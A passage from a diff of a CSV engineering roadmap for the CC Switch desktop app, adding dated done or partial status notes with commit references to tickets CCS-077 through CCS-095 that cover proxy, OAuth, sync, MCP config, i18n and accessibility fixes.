 **Problem.** (a) While a long request that already failed over to P2 is in flight, the user turns auto-failover off, or clicks a provider in the tray (which sets auto_failover_enabled=0). When the request succeeds, try_switch makes P2 current and overrides the explicit choice. (b) Overlapping requests that succeeded on different providers race, and the last spawned task wins regardless of order. (c) When the local current-provider setting is empty (fresh install, or cleared after an import), the first successful request is counted as a failover and rewrites the backup, the live file and the DB.
 
@@ -2953,11 +3105,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B1-09 (verified:confirmed), B1-16 (verified:confirmed), P2-10 (verified:confirmed), P2-11 (verified:confirmed), P2-13 (verified:confirmed), P2-14 (verified:confirmed) · previous roadmap: PRODUCT-13, PROXY-11, PROXY-19, PROXY-27
 "
-CCS-077,"OAuth control plane: read locks during polling, timeouts, single-flight refresh, 401 invalidation",fix,Proxy correctness,M2,P2,medium,L,main+pr1,present,CCS-004,"fix,p2,m2,oauth,concurrency",B4-03 X2-05 B8-23 B4-06 P3-10 X2-06 B4-08,"### CCS-077 — OAuth control plane: read locks during polling, timeouts, single-flight refresh, 401 invalidation
+CCS-077,"OAuth control plane: read locks during polling, timeouts, single-flight refresh, 401 invalidation",fix,Proxy correctness,M2,P2,medium,L,main+pr1,present,done,"Done in B16 (3abb90463, e0d010e76).",CCS-004,"fix,p2,m2,oauth,concurrency",B4-03 X2-05 B8-23 B4-06 P3-10 X2-06 B4-08,"### CCS-077 — OAuth control plane: read locks during polling, timeouts, single-flight refresh, 401 invalidation
 
 `fix` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B16 (3abb90463, e0d010e76).
 
 **Problem.** While the UI polls a device code (every 8 s or more, for the life of the code), each poll blocks all proxied Copilot traffic (or all Codex OAuth traffic) for that poll's round trip. If the connection stalls, one poll freezes that traffic for up to 600 s. setInterval keeps firing during slow polls, so writers queue up and run back to back; that can provoke GitHub `slow_down`, and the backend discards the new interval. Clicking remove or logout during an in-flight token refresh waits behind the refresh, and new proxy requests queue behind that writer.
 
@@ -2999,11 +3153,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream partia
 
 Sources: B4-03 (verified:confirmed), X2-05 (finder-reported), B8-23 (verified:confirmed), B4-06 (verified:confirmed), P3-10 (finder-reported), X2-06 (finder-reported), B4-08 (verified:confirmed) · previous roadmap: PERF-44
 "
-CCS-078,Forward upstream rate-limit headers and render errors in the client's protocol,improve,Proxy correctness,M2,P2,medium,M,main+pr1,present,CCS-004,"improve,p2,m2,proxy,errors",B2-13 B2-20 P2-20,"### CCS-078 — Forward upstream rate-limit headers and render errors in the client's protocol
+CCS-078,Forward upstream rate-limit headers and render errors in the client's protocol,improve,Proxy correctness,M2,P2,medium,M,main+pr1,present,done,Done in B13 (cd909dd57).,CCS-004,"improve,p2,m2,proxy,errors",B2-13 B2-20 P2-20,"### CCS-078 — Forward upstream rate-limit headers and render errors in the client's protocol
 
 `improve` · **P2** · M2 · track D (Proxy correctness) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B13 (cd909dd57).
 
 **Problem.** On a 429 or 529, clients never see retry-after, x-should-retry, anthropic-ratelimit-* or request-id. The Anthropic and OpenAI SDKs then fall back to blind exponential backoff, which keeps hitting a rate-limited key, and users cannot quote a provider request id in support tickets. Claude Code cannot parse an OpenAI or Gemini error envelope, so it shows a generic error. On the raw path, a 3xx from a misconfigured base URL reaches the client without its Location header.
 
@@ -3049,11 +3205,13 @@ cray and upstream have the same header-less UpstreamError.
 
 Sources: B2-13 (verified:partially), B2-20 (verified:confirmed), P2-20 (verified:confirmed) · previous roadmap: PROXY-26, PROXY-31, SEC-14
 "
-CCS-079,Stop Gemini backfill resurrecting mcpServers and preserve settings.json comments,fix,Live config and local-data integrity,M2,P2,medium,S,main+pr1,present,CCS-004,"fix,p2,m2,gemini,live-config",B7a-02 B7b-05 P5-06,"### CCS-079 — Stop Gemini backfill resurrecting mcpServers and preserve settings.json comments
+CCS-079,Stop Gemini backfill resurrecting mcpServers and preserve settings.json comments,fix,Live config and local-data integrity,M2,P2,medium,S,main+pr1,present,done,Done in B19 (e7067df93).,CCS-004,"fix,p2,m2,gemini,live-config",B7a-02 B7b-05 P5-06,"### CCS-079 — Stop Gemini backfill resurrecting mcpServers and preserve settings.json comments
 
 `fix` · **P2** · M2 · track E (Live config and local-data integrity) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B19 (e7067df93).
 
 **Problem.** Scenario: switch Gemini A -> B, delete MCP server 'github' in CC Switch, change Gemini CLI preferences, then switch back to A.
 - 'github' reappears in ~/.gemini/settings.json and is never removed.
@@ -3091,11 +3249,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B7a-02 (verified:confirmed), B7b-05 (verified:confirmed), P5-06 (finder-reported) · previous roadmap: CFG-40, CFG-42
 "
-CCS-080,MCP lifecycle: remove from every app before deleting the row; respect enabled:false,fix,Live config and local-data integrity,M2,P2,medium,M,main+pr1,partial,CCS-004,"fix,p2,m2,mcp",B9-12 I3-07 B9-10 B9-11,"### CCS-080 — MCP lifecycle: remove from every app before deleting the row; respect enabled:false
+CCS-080,MCP lifecycle: remove from every app before deleting the row; respect enabled:false,fix,Live config and local-data integrity,M2,P2,medium,M,main+pr1,partial,partial,"MCP delete cleans every app with aggregated errors, user entries and enabled:false kept, Codex url-only import fixed (B19). Remaining (maintainer decision): atomic MCP upsert (current) vs partial apply.",CCS-004,"fix,p2,m2,mcp",B9-12 I3-07 B9-10 B9-11,"### CCS-080 — MCP lifecycle: remove from every app before deleting the row; respect enabled:false
 
 `fix` · **P2** · M2 · track E (Live config and local-data integrity) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. MCP delete cleans every app with aggregated errors, user entries and enabled:false kept, Codex url-only import fixed (B19). Remaining (maintainer decision): atomic MCP upsert (current) vs partial apply.
 
 **Problem.** Suppose ~/.claude.json is temporarily unparsable (Claude Code mid-write) or contains a non-object user entry. Deleting a server removes the DB row, fails at Claude and never removes it from Codex/Gemini/OpenCode/Hermes; those live entries are orphaned and invisible in CC Switch. Enabling a server for claude+codex+gemini fails at Claude and leaves Codex and Gemini unwritten, while the DB, and the UI after reload, shows all three enabled.
 
@@ -3133,11 +3293,13 @@ Status: main **present** · PR #1 **partial** · cray present · upstream presen
 
 Sources: B9-12 (verified:confirmed), I3-07 (finder-reported), B9-10 (verified:confirmed), B9-11 (verified:confirmed) · previous roadmap: CFG-16, CFG-40, CFG-42, SVC-12
 "
-CCS-081,"OpenCode: read-only OMO import, back up hand-edited .jsonc, honour OPENCODE_CONFIG and opencode.jsonc",fix,Live config and local-data integrity,M2,P2,medium,L,main+pr1,partial,CCS-004,"fix,p2,m2,opencode",B9-17 B9-18 P5-15 B7b-11,"### CCS-081 — OpenCode: read-only OMO import, back up hand-edited .jsonc, honour OPENCODE_CONFIG and opencode.jsonc
+CCS-081,"OpenCode: read-only OMO import, back up hand-edited .jsonc, honour OPENCODE_CONFIG and opencode.jsonc",fix,Live config and local-data integrity,M2,P2,medium,L,main+pr1,partial,partial,"OMO startup import read-only, pins kept within a family, JSONC preserved, OMO backups, OPENCODE_CONFIG_DIR and macOS login-shell env (B20). Remaining: remember pins across Slim/standard switches; delete_config_file removes every candidate file; compile the macOS login-shell capture on a macOS runner.",CCS-004,"fix,p2,m2,opencode",B9-17 B9-18 P5-15 B7b-11,"### CCS-081 — OpenCode: read-only OMO import, back up hand-edited .jsonc, honour OPENCODE_CONFIG and opencode.jsonc
 
 `fix` · **P2** · M2 · track E (Live config and local-data integrity) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. OMO startup import read-only, pins kept within a family, JSONC preserved, OMO backups, OPENCODE_CONFIG_DIR and macOS login-shell env (B20). Remaining: remember pins across Slim/standard switches; delete_config_file removes every candidate file; compile the macOS login-shell capture on a macOS runner.
 
 **Problem.** Consider an OpenCode user with both oh-my-openagent.jsonc and oh-my-opencode-slim.jsonc, standard active. On CC Switch's first launch the SLIM import runs last, so opencode.json ends up with only the Slim plugin and the DB marks Slim current: OpenCode silently switches agent framework. A user who pinned oh-my-opencode@3.1.0 is moved to @latest. A user who removed the plugin but kept the config gets it re-enabled. Every imported .jsonc loses its comments and key order.
 
@@ -3175,11 +3337,13 @@ Status: main **present** · PR #1 **partial** · cray present · upstream presen
 
 Sources: B9-17 (verified:confirmed), B9-18 (verified:confirmed), P5-15 (finder-reported), B7b-11 (verified:partially) · previous roadmap: CFG-07, CFG-09, SVC-47
 "
-CCS-082,Make ProviderMeta forward-compatible and validate OpenCode/OpenClaw structure at save,fix,Live config and local-data integrity,M2,P2,medium,M,main+pr1,partial,CCS-004,"fix,p2,m2,provider,compat",B7a-06 B7a-21 I3-08,"### CCS-082 — Make ProviderMeta forward-compatible and validate OpenCode/OpenClaw structure at save
+CCS-082,Make ProviderMeta forward-compatible and validate OpenCode/OpenClaw structure at save,fix,Live config and local-data integrity,M2,P2,medium,M,main+pr1,partial,done,"Done in B20 (2d579899b, cc9c64bb1, 84da107f0, d6da14b98).",CCS-004,"fix,p2,m2,provider,compat",B7a-06 B7a-21 I3-08,"### CCS-082 — Make ProviderMeta forward-compatible and validate OpenCode/OpenClaw structure at save
 
 `fix` · **P2** · M2 · track E (Live config and local-data integrity) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B20 (2d579899b, cc9c64bb1, 84da107f0, d6da14b98).
 
 **Problem.** A device on version N+1 writes a new meta field or a new enum variant. A device on version N downloads the dump:
 - Unknown fields are dropped.
@@ -3219,11 +3383,13 @@ The next save on N, for example the full-row backfill on every switch-away (mod.
 
 Sources: B7a-06 (verified:confirmed), B7a-21 (verified:confirmed), I3-08 (finder-reported) · previous roadmap: CFG-24, DB-24
 "
-CCS-083,Fix S3 key encoding and China/FIPS/dualstack endpoints,fix,"Sync, backup and usage data",M2,P2,medium,S,main+pr1,present,CCS-004,"fix,p2,m2,sync,s3",B10-08 B10-17 B10-22,"### CCS-083 — Fix S3 key encoding and China/FIPS/dualstack endpoints
+CCS-083,Fix S3 key encoding and China/FIPS/dualstack endpoints,fix,"Sync, backup and usage data",M2,P2,medium,S,main+pr1,present,done,Done in B21 (35967b451).,CCS-004,"fix,p2,m2,sync,s3",B10-08 B10-17 B10-22,"### CCS-083 — Fix S3 key encoding and China/FIPS/dualstack endpoints
 
 `fix` · **P2** · M2 · track F (Sync, backup and usage data) · severity medium · effort S · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B21 (35967b451).
 
 **Problem.** A profile such as 'work+home' or 'mac(office)' makes every S3 request fail with 403 SignatureDoesNotMatch. s3_status_error reports that as 'verify your Access Key ID and Secret', so users chase the wrong problem. A '#' in the profile truncates all three keys to the same object. The upload then 'succeeds', but manifest.json overwrites db.sql and every later download fails verification. The same profile works on WebDAV, because path_segments_mut encodes it correctly.
 
@@ -3259,11 +3425,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B10-08 (verified:confirmed), B10-17 (verified:confirmed), B10-22 (verified:confirmed) · previous roadmap: SVC-15
 "
-CCS-084,Finish DB-20 tombstones or remove them; derive auto-sync triggers from SYNC_SYNCED_TABLES,fix,"Sync, backup and usage data",M2,P2,low,XL,pr1-new-code,present,CCS-004,"fix,p2,m2,sync,db",P4-10 P4-12 B10-21 B6-07,"### CCS-084 — Finish DB-20 tombstones or remove them; derive auto-sync triggers from SYNC_SYNCED_TABLES
+CCS-084,Finish DB-20 tombstones or remove them; derive auto-sync triggers from SYNC_SYNCED_TABLES,fix,"Sync, backup and usage data",M2,P2,low,XL,pr1-new-code,present,partial,"Tombstones of live rows purged on import/restore, migration v30 resets upgraded row stamps, one table drives auto-sync (B07, B09). Remaining: maintainer approval of the row-merge design (HLC, tie-break, tombstone export, retention) before merge code.",CCS-004,"fix,p2,m2,sync,db",P4-10 P4-12 B10-21 B6-07,"### CCS-084 — Finish DB-20 tombstones or remove them; derive auto-sync triggers from SYNC_SYNCED_TABLES
 
 `fix` · **P2** · M2 · track F (Sync, backup and usage data) · severity low · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Tombstones of live rows purged on import/restore, migration v30 resets upgraded row stamps, one table drives auto-sync (B07, B09). Remaining: maintainer approval of the row-merge design (HLC, tie-break, tombstone export, retention) before merge code.
 
 **Problem.** Today deletions propagate only by whole-snapshot replacement. A force-upload from a device that missed a deletion resurrects the row everywhere. Restoring yesterday's backup to undo a provider delete leaves a tombstone beside the restored provider. Once a row merge starts using tombstones, that provider (or one re-added by a forced download) would be deleted again. Because v22 stamped the upgrade time, the device upgraded last would win every last-writer-wins comparison. Concurrent edits tie on rev, and clock skew decides the rest.
 
@@ -3301,11 +3469,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P4-10 (spot-checked:confirmed), P4-12 (finder-reported), B10-21 (verified:confirmed), B6-07 (verified:confirmed) · previous roadmap: DB-06, DB-28
 "
-CCS-085,Make the Claude common-config editor a draft; fix EndpointSpeedTest and preset reset bugs,fix,"Frontend correctness, a11y and i18n",M2,P2,high,M,main+pr1,present,CCS-004,"fix,p2,m2,frontend,forms",F1-04 F1-08 F1-09 F1-17,"### CCS-085 — Make the Claude common-config editor a draft; fix EndpointSpeedTest and preset reset bugs
+CCS-085,Make the Claude common-config editor a draft; fix EndpointSpeedTest and preset reset bugs,fix,"Frontend correctness, a11y and i18n",M2,P2,high,M,main+pr1,present,done,"Done in B23 (0ec64e5fb, e5c51a341, 221755f8a).",CCS-004,"fix,p2,m2,frontend,forms",F1-04 F1-08 F1-09 F1-17,"### CCS-085 — Make the Claude common-config editor a draft; fix EndpointSpeedTest and preset reset bugs
 
 `fix` · **P2** · M2 · track G (Frontend correctness, a11y and i18n) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B23 (0ec64e5fb, e5c51a341, 221755f8a).
 
 **Problem.** Cancel cannot undo anything. Each keystroke has already changed the global Claude snippet, the active provider's live settings file and possibly the commonConfigEnabled flag of legacy providers. A user who experiments and then cancels ends up with different effective settings for every Claude provider that uses common config.
 
@@ -3344,11 +3514,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: F1-04 (verified:confirmed), F1-08 (verified:confirmed), F1-09 (verified:confirmed), F1-17 (verified:confirmed) · previous roadmap: FE-PROV-10, FE-PROV-18, FE-PROV-27, FE-PROV-45
 "
-CCS-086,"Add i18n parity CI (keys, placeholders, plurals) and prune orphan locale keys",improve,"Frontend correctness, a11y and i18n",M2,P2,medium,M,main+pr1,partial,CCS-004,"improve,p2,m2,i18n,ci",F5-10 F5-09 F5-11 F5-08 F5-13,"### CCS-086 — Add i18n parity CI (keys, placeholders, plurals) and prune orphan locale keys
+CCS-086,"Add i18n parity CI (keys, placeholders, plurals) and prune orphan locale keys",improve,"Frontend correctness, a11y and i18n",M2,P2,medium,M,main+pr1,partial,done,Done in B24 (4719777ca).,CCS-004,"improve,p2,m2,i18n,ci",F5-10 F5-09 F5-11 F5-08 F5-13,"### CCS-086 — Add i18n parity CI (keys, placeholders, plurals) and prune orphan locale keys
 
 `improve` · **P2** · M2 · track G (Frontend correctness, a11y and i18n) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B24 (4719777ca).
 
 **Problem.** Any feature PR can silently drop keys from one to three locales, and only users notice. Today zh-TW is missing 30 keys and has 2 orphans. English users see Chinese text in places such as the toast after stopping the proxy ('代理服务已停止'), the 'unpriced' cell in request logs, and the failover tooltip.
 
@@ -3388,11 +3560,13 @@ Status: main **present** · PR #1 **partial** · cray partial · upstream presen
 
 Sources: F5-10 (spot-checked:confirmed), F5-09 (finder-reported), F5-11 (finder-reported), F5-08 (finder-reported), F5-13 (finder-reported)
 "
-CCS-087,Fix broken provider presets and add table-driven preset invariant tests,fix,"Frontend correctness, a11y and i18n",M2,P2,medium,L,main+pr1,present,CCS-004,"fix,p2,m2,presets,testing",F5-20 F5-01 F5-02 F5-03 F5-04 F5-05 F5-06 F5-07 F5-22,"### CCS-087 — Fix broken provider presets and add table-driven preset invariant tests
+CCS-087,Fix broken provider presets and add table-driven preset invariant tests,fix,"Frontend correctness, a11y and i18n",M2,P2,medium,L,main+pr1,present,done,"Done in B23 (4e6d76de0, e5c51a341, 221755f8a).",CCS-004,"fix,p2,m2,presets,testing",F5-20 F5-01 F5-02 F5-03 F5-04 F5-05 F5-06 F5-07 F5-22,"### CCS-087 — Fix broken provider presets and add table-driven preset invariant tests
 
 `fix` · **P2** · M2 · track G (Frontend correctness, a11y and i18n) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B23 (4e6d76de0, e5c51a341, 221755f8a).
 
 **Problem.** Preset defects reach users. Each one in this report was found by hand, and every other change touches 5 or more preset files.
 
@@ -3436,11 +3610,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: F5-20 (spot-checked:confirmed), F5-01 (finder-reported), F5-02 (finder-reported), F5-03 (finder-reported), F5-04 (finder-reported), F5-05 (finder-reported), F5-06 (finder-reported), F5-07 (finder-reported), F5-22 (finder-reported)
 "
-CCS-088,Test optimistic mutations and proxy panels against a real QueryClient + MSW,improve,"Frontend correctness, a11y and i18n",M2,P2,medium,M,pr1-new-code,present,CCS-004,"improve,p2,m2,frontend,testing",P7-14 F3-10 F4-22,"### CCS-088 — Test optimistic mutations and proxy panels against a real QueryClient + MSW
+CCS-088,Test optimistic mutations and proxy panels against a real QueryClient + MSW,improve,"Frontend correctness, a11y and i18n",M2,P2,medium,M,pr1-new-code,present,done,"Done in B24 (08d1a4b5c, c686e1856, 6f53e8b7e).",CCS-004,"improve,p2,m2,frontend,testing",P7-14 F3-10 F4-22,"### CCS-088 — Test optimistic mutations and proxy panels against a real QueryClient + MSW
 
 `improve` · **P2** · M2 · track G (Frontend correctness, a11y and i18n) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B24 (08d1a4b5c, c686e1856, 6f53e8b7e).
 
 **Problem.** The highest-risk new behaviours (optimistic switch/delete with Undo, event-driven invalidation) pass green tests while broken.
 
@@ -3476,11 +3652,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P7-14 (spot-checked:confirmed), F3-10 (verified:confirmed), F4-22 (verified:confirmed) · previous roadmap: FE-UI-42, SESS-23
 "
-CCS-089,Introduce a structured IPC error contract and translate backend errors in all four locales,refactor,"Frontend correctness, a11y and i18n",M3,P1,high,XL,main+pr1,partial,CCS-004,"refactor,p1,m3,errors,i18n",X4-07 X4-08 X4-06 B8-14 F2-09 B7a-16 B1-20 X4-09 X4-10,"### CCS-089 — Introduce a structured IPC error contract and translate backend errors in all four locales
+CCS-089,Introduce a structured IPC error contract and translate backend errors in all four locales,refactor,"Frontend correctness, a11y and i18n",M3,P1,high,XL,main+pr1,partial,partial,"First increment: i18n.rs owns locale selection, structured AppError payloads render localized, backend error-key test (B25). Remaining: move 184 allowlisted localized keys to localized_with and translate them; migrate commands still returning String; remove frontend error text matching.",CCS-004,"refactor,p1,m3,errors,i18n",X4-07 X4-08 X4-06 B8-14 F2-09 B7a-16 B1-20 X4-09 X4-10,"### CCS-089 — Introduce a structured IPC error contract and translate backend errors in all four locales
 
 `refactor` · **P1** · M3 · track G (Frontend correctness, a11y and i18n) · severity high · effort XL · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. First increment: i18n.rs owns locale selection, structured AppError payloads render localized, backend error-key test (B25). Remaining: move 184 allowlisted localized keys to localized_with and translate them; migrate commands still returning String; remove frontend error text matching.
 
 **Problem.** Every backend error reaches users as a raw mixed-language string ('中文 (English)') whatever the UI language. Translations can only be added through string matching that breaks silently when backend wording changes. The UI also cannot attach error-specific actions (retry, open settings, show path) to a stable code.
 
@@ -3524,11 +3702,13 @@ Status: main **present** · PR #1 **partial** · cray present · upstream presen
 
 Sources: X4-07 (spot-checked:confirmed), X4-08 (finder-reported), X4-06 (finder-reported), B8-14 (verified:partially), F2-09 (verified:confirmed), B7a-16 (verified:confirmed), B1-20 (verified:confirmed), X4-09 (finder-reported), X4-10 (finder-reported) · previous roadmap: CMD-12, CMD-13, FE-ARCH-11, PROXY-31, SVC-21, SVC-22
 "
-CCS-090,Stream sync artifacts to temp files instead of holding up to 2x512 MB in memory (SVC-36),improve,"Sync, backup and usage data",M3,P2,medium,L,pr1-new-code,present,CCS-004,"improve,p2,m3,sync,performance",P4-11 X2-08,"### CCS-090 — Stream sync artifacts to temp files instead of holding up to 2x512 MB in memory (SVC-36)
+CCS-090,Stream sync artifacts to temp files instead of holding up to 2x512 MB in memory (SVC-36),improve,"Sync, backup and usage data",M3,P2,medium,L,pr1-new-code,present,partial,"First increment: blocking sync work off the async workers, plaintext dropped after sealing, sync export memory independent of log tables (B22). Remaining: stream artifacts through temp files with a chunked AEAD (manifest v5) for the RSS < 64 MB criterion.",CCS-004,"improve,p2,m3,sync,performance",P4-11 X2-08,"### CCS-090 — Stream sync artifacts to temp files instead of holding up to 2x512 MB in memory (SVC-36)
 
 `improve` · **P2** · M3 · track F (Sync, backup and usage data) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. First increment: blocking sync work off the async workers, plaintext dropped after sealing, sync export memory independent of log tables (B22). Remaining: stream artifacts through temp files with a chunked AEAD (manifest v5) for the RSS < 64 MB criterion.
 
 **Problem.** Peak memory is about twice the skills zip size on both encrypted upload and download, up to roughly 1 GB at the cap, in a desktop process that also hosts the proxy. The synchronous apply step also blocks a runtime worker. Typical skills zips are small, so this mainly affects users with large skill folders.
 
@@ -3560,11 +3740,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: P4-11 (spot-checked:confirmed), X2-08 (finder-reported)
 "
-CCS-091,"Accessibility pass: focus containment in panels, virtualized list focus, combobox, labels",improve,"Frontend correctness, a11y and i18n",M3,P2,medium,M,main+pr1,partial,CCS-004,"improve,p2,m3,a11y,frontend",F1-13 P7-09 P7-10 F1-14 F4-17 F1-20,"### CCS-091 — Accessibility pass: focus containment in panels, virtualized list focus, combobox, labels
+CCS-091,"Accessibility pass: focus containment in panels, virtualized list focus, combobox, labels",improve,"Frontend correctness, a11y and i18n",M3,P2,medium,M,main+pr1,partial,done,"Done in B27 (788f3bcdf, 7d2fa1a7e).",CCS-004,"improve,p2,m3,a11y,frontend",F1-13 P7-09 P7-10 F1-14 F4-17 F1-20,"### CCS-091 — Accessibility pass: focus containment in panels, virtualized list focus, combobox, labels
 
 `improve` · **P2** · M3 · track G (Frontend correctness, a11y and i18n) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B27 (788f3bcdf, 7d2fa1a7e).
 
 **Problem.** Screen-reader users are not told that a modal opened and can tab into the hidden list. Keyboard focus stays on the trigger behind the panel and is lost to <body> on close. Shortcuts change UI the user cannot see.
 
@@ -3605,11 +3787,13 @@ Status: main **present** · PR #1 **partial** · cray present · upstream partia
 
 Sources: F1-13 (verified:confirmed), P7-09 (finder-reported), P7-10 (finder-reported), F1-14 (verified:partially), F4-17 (verified:confirmed), F1-20 (verified:confirmed) · previous roadmap: FE-ARCH-16, FE-ARCH-20, FE-PROV-14, FE-UI-12, PRODUCT-28
 "
-CCS-092,"Take backups/exports from a WAL read snapshot, recover from mutex poisoning, move cost math out of the DB lock",improve,"Platform, performance and developer experience",M3,P2,medium,S,pr1-new-code,not-checked,CCS-004,"improve,p2,m3,db,performance",P4-14 B6-11 P4-04,"### CCS-092 — Take backups/exports from a WAL read snapshot, recover from mutex poisoning, move cost math out of the DB lock
+CCS-092,"Take backups/exports from a WAL read snapshot, recover from mutex poisoning, move cost math out of the DB lock",improve,"Platform, performance and developer experience",M3,P2,medium,S,pr1-new-code,not-checked,done,Done in B22 (01edb8bbb).,CCS-004,"improve,p2,m3,db,performance",P4-14 B6-11 P4-04,"### CCS-092 — Take backups/exports from a WAL read snapshot, recover from mutex poisoning, move cost math out of the DB lock
 
 `improve` · **P2** · M3 · track H (Platform, performance and developer experience) · severity medium · effort S · applies to `pr1-new-code`
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B22 (01edb8bbb).
 
 **Problem.** Backups at startup and at every interval, Safety backups before each import or restore, and full exports stall every main-connection user and the usage writer. The stall lasts as long as a whole-file copy and grows with the log table. A Safety backup taken before an import also postpones the next Auto backup by a full interval.
 
@@ -3643,11 +3827,13 @@ Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · ups
 
 Sources: P4-14 (finder-reported), B6-11 (verified:confirmed), P4-04 (finder-reported) · previous roadmap: DB-03, DB-05, DB-09, PERF-17
 "
-CCS-093,Cache per-app proxy runtime config and current provider; cut per-request clones,improve,"Platform, performance and developer experience",M3,P2,medium,M,main+pr1,partial,CCS-004,"improve,p2,m3,proxy,performance",X2-03 X2-17 X2-14,"### CCS-093 — Cache per-app proxy runtime config and current provider; cut per-request clones
+CCS-093,Cache per-app proxy runtime config and current provider; cut per-request clones,improve,"Platform, performance and developer experience",M3,P2,medium,M,main+pr1,partial,done,Done in B26 (23dfcd67c).,CCS-004,"improve,p2,m3,proxy,performance",X2-03 X2-17 X2-14,"### CCS-093 — Cache per-app proxy runtime config and current provider; cut per-request clones
 
 `improve` · **P2** · M3 · track H (Platform, performance and developer experience) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B26 (23dfcd67c).
 
 **Problem.** Bookkeeping cost grows with the number of configured providers: with 40 Claude providers, the existence check alone runs 41 statements. Every statement re-acquires the global DB mutex, so request latency rises whenever the UI or a background sync touches the DB. Healthy steady-state traffic still writes provider_health on every request.
 
@@ -3679,11 +3865,13 @@ Status: main **present** · PR #1 **partial** · cray present · upstream presen
 
 Sources: X2-03 (spot-checked:confirmed), X2-17 (finder-reported), X2-14 (finder-reported)
 "
-CCS-094,Lazy-load locales and first-run/deep-link dialogs and enforce a startup bundle budget,improve,"Platform, performance and developer experience",M3,P2,low,S,pr1-new-code,not-checked,CCS-004,"improve,p2,m3,frontend,performance",P7-16 F5-12,"### CCS-094 — Lazy-load locales and first-run/deep-link dialogs and enforce a startup bundle budget
+CCS-094,Lazy-load locales and first-run/deep-link dialogs and enforce a startup bundle budget,improve,"Platform, performance and developer experience",M3,P2,low,S,pr1-new-code,not-checked,done,"Done in B27 (828039b82, 7d2fa1a7e).",CCS-004,"improve,p2,m3,frontend,performance",P7-16 F5-12,"### CCS-094 — Lazy-load locales and first-run/deep-link dialogs and enforce a startup bundle budget
 
 `improve` · **P2** · M3 · track H (Platform, performance and developer experience) · severity low · effort S · applies to `pr1-new-code`
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B27 (828039b82, 7d2fa1a7e).
 
 **Problem.** Cold-start parse and execute cost grows with every shell-level feature. Without a budget, regressions like this go unnoticed.
 
@@ -3713,11 +3901,13 @@ Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · ups
 
 Sources: P7-16 (finder-reported), F5-12 (finder-reported)
 "
-CCS-095,"Make crash reports actionable: symbols, size cap, frontend ErrorBoundary, no env leakage",improve,"Platform, performance and developer experience",M3,P2,medium,L,main,not-checked,,"improve,p2,m3,observability",X4-12 X4-13 B8-22 X3-11,"### CCS-095 — Make crash reports actionable: symbols, size cap, frontend ErrorBoundary, no env leakage
+CCS-095,"Make crash reports actionable: symbols, size cap, frontend ErrorBoundary, no env leakage",improve,"Platform, performance and developer experience",M3,P2,medium,L,main,not-checked,done,"Done in B27 (9bf9e2fa6, 7d2fa1a7e).",,"improve,p2,m3,observability",X4-12 X4-13 B8-22 X3-11,"### CCS-095 — Make crash reports actionable: symbols, size cap, frontend ErrorBoundary, no env leakage
 
 `improve` · **P2** · M3 · track H (Platform, performance and developer experience) · severity medium · effort L · applies to `main`
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked
+
+Ticket status (2026-12-16): **done**. Done in B27 (9bf9e2fa6, 7d2fa1a7e).
 
